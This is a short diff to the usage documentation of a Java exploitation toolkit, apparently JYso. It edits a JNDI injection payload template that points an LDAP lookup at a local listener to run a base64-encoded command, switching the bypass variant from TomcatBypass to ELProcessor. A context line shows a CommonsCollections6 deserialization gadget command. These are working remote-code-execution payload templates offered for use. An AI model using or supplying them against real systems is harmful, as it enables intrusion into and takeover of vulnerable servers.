@@ -357,7 +357,7 @@ java -jar JYso-[version].jar -y -g [Gadget] -p "CC:CommonsCollections6:b3BlbiAtY
 
 + JNDI-Injection-Exploit 用法：
 ```
-${jndi:ldap://127.0.0.1:1389/[Basic or TomcatBypass ]/command/base64/[base64cmd]}
+${jndi:ldap://127.0.0.1:1389/[Basic or ELProcessor]/command/base64/[base64cmd]}
 ```
 
 + ysoserial
